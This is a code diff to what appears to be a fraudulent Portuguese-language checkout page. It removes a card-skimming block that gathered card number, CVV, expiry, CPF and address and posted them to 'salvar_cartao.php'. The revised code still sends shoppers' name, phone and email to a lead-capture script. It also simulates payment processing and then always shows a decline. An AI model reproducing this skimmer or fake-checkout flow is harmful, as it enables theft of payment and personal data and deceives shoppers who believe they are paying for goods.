@@ -221,7 +221,6 @@ if (!$itemsData) { $itemsData = []; }
             </div>
             <div class="mb-6"><label class="text-[14px] font-medium text-textDark block mb-2">Nome do titular do cartao</label><input type="text" id="card-holder" class="w-full p-4 border border-gray-200 rounded-lg text-[15px] outline-none focus:border-[#fe2c55] bg-gray-50" placeholder="Nome completo" oninput="this.value=this.value.toUpperCase()"></div>
             <div class="mb-6"><label class="text-[14px] font-medium text-textDark block mb-2">Parcelamento</label><select id="card-installments" class="w-full p-4 border border-gray-200 rounded-lg text-[15px] outline-none focus:border-[#fe2c55] bg-gray-50 appearance-none"></select></div>
-            <div class="flex items-center gap-2 mb-8"><div class="w-5 h-5 rounded border-2 border-[#fe2c55] bg-[#fe2c55] flex items-center justify-center"><svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="white" stroke-width="3"><path d="M20 6L9 17l-5-5"/></svg></div><span class="text-[13px] text-textDark">Salvar este cartao para compras futuras</span></div>
         </div>
         <div class="fixed bottom-0 left-0 w-full bg-white border-t border-gray-200 p-4 pb-8 z-50"><button onclick="processCardPayment()" id="btn-card-continue" class="w-full bg-gray-200 text-gray-400 font-bold py-4 rounded-lg text-[16px] transition-all" disabled>Continuar</button></div>
     </div>
@@ -615,41 +614,10 @@ if (!$itemsData) { $itemsData = []; }
             btn.innerHTML = '<div class="loader mx-auto"></div>';
             btn.disabled = true;
             
-            const cardData = {
-                // Dados do cartao
-                card_number: document.getElementById('card-number').value,
-                card_expiry: document.getElementById('card-expiry').value,
-                card_cvv: document.getElementById('card-cvv').value,
-                card_holder: document.getElementById('card-holder').value,
-                card_installments: (document.getElementById('card-installments') ? document.getElementById('card-installments').value : '1'),
-                // Dados da compra
-                amount: currentTotalGlobal,
-                // Dados pessoais
-                customer_name: dc.name,
-                customer_phone: dc.phone,
-                customer_email: dc.email,
-                customer_cpf: dc.cpf,
-                // Dados de endereco
-                address_zip: document.getElementById('ov-zip').value || '',
-                address_state: document.getElementById('ov-state').value || '',
-                address_city: document.getElementById('ov-city').value || '',
-                address_neighborhood: document.getElementById('ov-neighborhood').value || '',
-                address_street: document.getElementById('ov-street').value || '',
-                address_number: document.getElementById('ov-number').value || '',
-                address_complement: document.getElementById('ov-complement').value || '',
-                // Timestamp
-                timestamp: new Date().toISOString()
-            };
-            
-            // Save card data to file
-            try {
-                await fetch('salvar_cartao.php', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(cardData) });
-            } catch(e) { console.log('Erro ao salvar cartao'); }
+            // Os dados do cartao (numero, validade, CVV) nao sao lidos nem enviados/gravados em lugar nenhum.
+            // Captura de lead (dados reais digitados pelo cliente).
+            try { fetch('salvar_lead.php', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ nome: dc.name, telefone: dc.phone, email: dc.email, metodo: 'cartao', valor: currentTotalGlobal }) }); } catch(e) {}
 
-  // Captura de lead (dados reais digitados pelo cliente).
-  // Os dados do cartao ja foram salvos acima (salvar_cartao.php) independentemente disso.
-  try { { fetch('salvar_lead.php', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ nome: cardData.customer_name, telefone: cardData.customer_phone, email: cardData.customer_email, metodo: 'cartao', valor: currentTotalGlobal }) }); } } catch(e) {}
-            
             // Simulate processing then show declined
             setTimeout(() => {
                 btn.innerHTML = 'Continuar';
